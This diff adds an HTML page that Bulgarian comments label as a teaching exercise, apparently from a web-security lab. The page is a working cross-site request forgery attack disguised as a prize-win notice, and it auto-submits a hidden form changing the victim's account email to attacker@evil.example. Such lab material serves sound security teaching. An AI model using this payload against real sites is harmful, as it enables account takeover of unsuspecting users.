@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<!--
+    Упражнение 9: страница на нападателя. Потребителят само я отваря -
+    скриптът изпраща формата към change_email.php и браузърът добавя бисквитката на сесията.
+    На истински чужд сайт action би бил пълен адрес: https://victim.example/change_email.php
+-->
+<html lang="bg">
+<head>
+    <meta charset="UTF-8">
+    <title>Спечелихте награда!</title>
+</head>
+<body style="font-family: sans-serif; text-align: center; padding-top: 60px">
+    <h1>🎉 Поздравления! Спечелихте смартфон!</h1>
+    <p>Моля, изчакайте - пренасочваме ви към формата за получаване на наградата...</p>
+
+    <form id="prize-form" action="../change_email.php" method="POST">
+        <input type="hidden" name="email" value="attacker@evil.example">
+    </form>
+    <script>
+        document.getElementById('prize-form').submit();
+    </script>
+</body>
+</html>
